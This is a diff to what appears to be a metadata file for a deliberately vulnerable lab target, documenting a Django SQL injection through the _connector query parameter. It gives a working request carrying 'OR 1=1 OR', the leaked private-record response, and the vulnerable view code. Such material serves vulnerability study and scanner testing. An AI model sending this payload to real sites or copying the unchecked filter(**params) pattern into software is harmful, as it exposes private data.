@@ -22,6 +22,41 @@ info:
     - https://shivasurya.me/security/django/2025/11/07/django-sql-injection-CVE-2025-64459.html
     - https://vulnerabletarget.com/VT-2025-64459
 
+vulnerabilities:
+  - id: connector_injection
+    name: "Query logic injection through the _connector parameter"
+    cwe: CWE-89
+    endpoint: /search/
+    method: GET
+    param: _connector
+    location: query
+    auth_required: false
+    description: |
+      The search view passes all query parameters to QuerySet.filter(). The
+      _connector parameter is an internal argument of Django and changes how the
+      conditions are joined. A normal search for the private record returns no
+      result. The same search with _connector returns it.
+    request: |
+      GET /search/?_connector=OR%201=1%20OR&title__icontains=Area%2051%20Plans&status=private HTTP/1.1
+      Host: {{Hostname}}
+    response: |
+      HTTP/1.1 200 OK
+      Content-Type: text/html; charset=utf-8
+
+      Area 51 Plans
+      private
+      Top secret plans. Do not distribute.
+
+technical: |
+  The view in vt202564459/views.py expands the request parameters into the filter:
+
+  SecretData.objects.filter(status='public', **params)
+
+  Django builds a Q object from these arguments. Q also takes the internal argument _connector, and affected versions do not check its value. The value goes into the SQL text between the conditions, so "OR 1=1 OR" makes the WHERE clause true for every row.
+
+impact: |
+  An attacker without an account removes the status='public' condition and reads the private records. The value of _connector becomes part of the SQL query, so the attacker controls the logic of the query.
+
 poc:
   nuclei:
     - "vt-2025-64459.nuclei.yaml"
